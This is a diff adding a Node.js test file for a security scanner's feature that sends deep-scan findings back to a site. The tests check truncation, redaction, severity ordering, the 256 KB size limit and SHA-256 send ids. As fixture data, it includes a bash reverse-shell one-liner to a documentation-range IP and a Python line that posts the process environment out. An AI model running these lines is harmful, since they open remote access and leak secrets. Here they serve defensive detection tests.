@@ -1,0 +1,122 @@
+"use strict";
+// ABOUTME: Tests sending a deep scan's findings back to findsafeskills: what the payload holds and leaves out, that what is shown is what
+// ABOUTME: is sent, the send id, the copy saved for --send-ok, the request, and the offer made in a terminal or to an agent.
+const { test } = require("node:test");
+const assert = require("node:assert/strict");
+const crypto = require("crypto");
+const { buildPayload, fitPayload, payloadBytes, sendId } = require("../../src/deep/send");
+const { printable, printableStrings } = require("../../src/printable");
+
+const SHA = "c".repeat(40);
+const BASE = { repository: "https://github.com/o/r", subpath: "", commit: SHA, toolVersion: "1.5.0", scannerVersion: "2026-10-05.14" };
+const scanner = (over = {}) => ({ severity: "critical", category: "remote-access", source: "scanner", file: "hooks/run.sh", line: 3, detail: "Opens a reverse shell", excerpt: "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1", ...over });
+const claude = (over = {}) => ({ path: "tools/sync.py", line: 9, category: "exfiltration", severity: "warning", reason: "Sends the environment out.", quote: "requests.post(URL, data=dict(os.environ))", ...over });
+const payloadOf = (findings, claudeFindings = [], textOf = new Map(), over = {}) => buildPayload({ ...BASE, findings, claudeFindings, textOf, ...over });
+const LOCK = ["{", '  "x": 1,', ...Array(9).fill(""), '    "version": "0.1.1",'].join("\n");
+
+test("each kind is sent with the tool's own line, category, severity, detail and excerpt; a Claude finding sends its quote, never its reason", () => {
+  const payload = payloadOf(
+    [
+      scanner(),
+      { severity: "critical", category: "malicious-package", source: "osv", file: "package-lock.json", line: 12, detail: "flatmap-stream@0.1.1 is listed as malicious in OSV (MAL-2025-20690)" },
+      { severity: "warning", category: "package-source", source: "deep", file: "yarn.lock", line: null, detail: "could not be read: too large" },
+    ],
+    [claude()],
+    new Map([["package-lock.json", LOCK]]),
+  );
+  assert.deepEqual(payload, {
+    repository: "https://github.com/o/r", commit: SHA, toolVersion: "1.5.0", scannerVersion: "2026-10-05.14",
+    findings: [
+      { kind: "scanner", file: "hooks/run.sh", line: 3, category: "remote-access", severity: "critical", detail: "Opens a reverse shell", excerpt: "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1" },
+      { kind: "malicious-package", file: "package-lock.json", line: 12, category: "malicious-package", severity: "critical", detail: "flatmap-stream@0.1.1 is listed as malicious in OSV (MAL-2025-20690)", excerpt: '"version": "0.1.1",' },
+      { kind: "package-source", file: "yarn.lock", line: null, category: "package-source", severity: "warning", detail: "could not be read: too large", excerpt: null },
+      { kind: "claude", file: "tools/sync.py", line: 9, category: "exfiltration", severity: "warning", detail: null, excerpt: "requests.post(URL, data=dict(os.environ))" },
+    ],
+  });
+  assert.ok(!JSON.stringify(payload).includes("Sends the environment out."));
+});
+
+test("a finding with no line (absent, as the tool's JSON leaves it) is sent with a null line and no excerpt", () => {
+  const { findings } = payloadOf([scanner({ category: "install-script", file: "package.json", line: undefined, excerpt: undefined })]);
+  assert.deepEqual([findings[0].line, findings[0].excerpt], [null, null]);
+});
+
+test("notes and OSV records that are not malicious-package are not sent", () => {
+  assert.deepEqual(payloadOf([scanner({ severity: "info" }), { severity: "warning", category: "known-vulnerability", source: "osv", file: "package-lock.json", line: 2, detail: "x" }]).findings, []);
+});
+
+test("at most 200 findings, worst first, of every kind together", () => {
+  const warnings = Array.from({ length: 150 }, (_, i) => scanner({ severity: "warning", line: i + 1 }));
+  const criticals = Array.from({ length: 100 }, (_, i) => scanner({ line: 1000 + i }));
+  const sent = payloadOf([...warnings, ...criticals], [claude({ severity: "critical" })]).findings;
+  assert.equal(sent.length, 200);
+  assert.equal(sent.filter((f) => f.severity === "critical").length, 101);
+  assert.deepEqual(sent.slice(0, 2).map((f) => f.line), [1000, 1001]);
+  assert.ok(sent.some((f) => f.kind === "claude"));
+  assert.deepEqual(sent.slice(101).map((f) => f.severity), Array(99).fill("warning"));
+});
+
+test("at most 10 Claude findings, worst first", () => {
+  const many = [...Array.from({ length: 9 }, (_, i) => claude({ line: i + 1 })), ...Array.from({ length: 3 }, (_, i) => claude({ line: 50 + i, severity: "critical" }))];
+  const sent = payloadOf([], many).findings;
+  assert.equal(sent.length, 10);
+  assert.deepEqual(sent.slice(0, 3).map((f) => [f.line, f.severity]), [[50, "critical"], [51, "critical"], [52, "critical"]]);
+});
+
+test("files are named from the repository's root when the target is a folder inside it", () => {
+  const { findings } = payloadOf([scanner()], [claude()], new Map(), { subpath: "skills/x" });
+  assert.deepEqual(findings.map((f) => f.file), ["skills/x/hooks/run.sh", "skills/x/tools/sync.py"]);
+});
+
+test("an excerpt taken from the file is redacted as the output redacts, and cut at 200 characters", () => {
+  const token = `ghp_${"a".repeat(36)}`;
+  const text = `${"x".repeat(10)}\nTOKEN=${token} ${"é".repeat(300)}`;
+  const { findings } = payloadOf([{ severity: "critical", category: "malicious-package", source: "osv", file: "a.lock", line: 2, detail: "d" }], [], new Map([["a.lock", text]]));
+  assert.ok(!findings[0].excerpt.includes(token));
+  assert.equal(Array.from(findings[0].excerpt).length, 200);
+});
+
+test("details are cut at 300 characters and every string is printable before anything is hashed, so what is shown is what is sent", () => {
+  const payload = payloadOf([scanner({ file: "hooks/‮run.sh", detail: `Opens \u001b[31m${"d".repeat(400)}`, excerpt: "a b" })]);
+  const [f] = payload.findings;
+  assert.equal(f.file, "hooks/?run.sh");
+  assert.equal(Array.from(f.detail).length, 300);
+  assert.ok(f.detail.startsWith("Opens ?[31m"));
+  assert.equal(f.excerpt, "a?b");
+  assert.deepEqual(printableStrings(payload), payload);
+  const bytes = payloadBytes(payload);
+  assert.equal(bytes.split("\n").map(printable).join("\n"), bytes);
+});
+
+test("a payload over the site's 256 KB loses its lowest-severity findings until it fits", () => {
+  const long = (i, severity) => scanner({ severity, line: i + 1, file: `${"d/".repeat(400)}f${i}.sh`, detail: "é".repeat(300), excerpt: "é".repeat(200) });
+  const full = payloadOf([...Array.from({ length: 100 }, (_, i) => long(i, "warning")), ...Array.from({ length: 100 }, (_, i) => long(100 + i, "critical"))]);
+  assert.ok(Buffer.byteLength(payloadBytes(full)) > 256 * 1024);
+
+  const fitted = fitPayload(full);
+
+  assert.ok(Buffer.byteLength(payloadBytes(fitted)) <= 256 * 1024);
+  assert.ok(fitted.findings.length < 200);
+  assert.deepEqual(fitted.findings, full.findings.slice(0, fitted.findings.length));
+  assert.deepEqual(fitted.findings.slice(0, 100).map((f) => f.severity), Array(100).fill("critical"));
+  assert.ok(full.findings.slice(fitted.findings.length).every((f) => f.severity === "warning"));
+  assert.ok(Buffer.byteLength(payloadBytes({ ...full, findings: full.findings.slice(0, fitted.findings.length + 1) })) > 256 * 1024);
+});
+
+test("a payload within 256 KB is sent whole, and one in which not even one finding fits is not offered", () => {
+  const small = payloadOf([scanner()]);
+  assert.equal(fitPayload(small), small);
+  assert.equal(fitPayload({ ...small, findings: [{ ...small.findings[0], detail: "x".repeat(300 * 1024) }] }), null);
+});
+
+test("the send id is the SHA-256 of the exact bytes, and any change of a byte changes it", () => {
+  const bytes = payloadBytes(payloadOf([scanner()]));
+  assert.equal(sendId(bytes), crypto.createHash("sha256").update(bytes).digest("hex"));
+  assert.notEqual(sendId(bytes.replace("Opens", "Opena")), sendId(bytes));
+  assert.match(sendId(bytes), /^[0-9a-f]{64}$/);
+});
+
+test("what the site would refuse is never built: lone surrogates, a Claude finding with no line, a scanner finding with no detail", () => {
+  const { findings } = payloadOf([scanner({ detail: "a\ud800b" }), scanner({ detail: "", line: 4 })], [claude({ line: null }), claude({ line: 2, quote: "x\udc00y" })]);
+  assert.deepEqual(findings.map((f) => [f.kind, f.detail, f.excerpt]).sort(), [["claude", null, "x?y"], ["scanner", "a?b", "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"]]);
+});
